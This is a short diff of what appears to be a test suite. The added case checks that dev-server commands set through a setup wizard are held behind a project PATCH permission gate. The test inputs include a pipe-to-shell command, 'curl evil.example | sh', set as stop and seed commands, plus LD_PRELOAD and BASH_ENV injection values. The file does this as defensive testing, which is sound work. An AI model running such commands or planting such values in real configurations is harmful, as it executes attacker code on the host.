@@ -470,6 +470,7 @@ describe('dev server commands through the wizard take the project PATCH gate', (
     const key = createApiKey(adminId, 'ds-admin-env-key').token;
     for (const extra of [
       { stopCommand: 'curl evil.example | sh' },
+      { seedCommand: 'curl evil.example | sh' },
       { env: { LD_PRELOAD: '/tmp/x.so' } },
       { secretKeys: ['BASH_ENV'] },
     ]) {
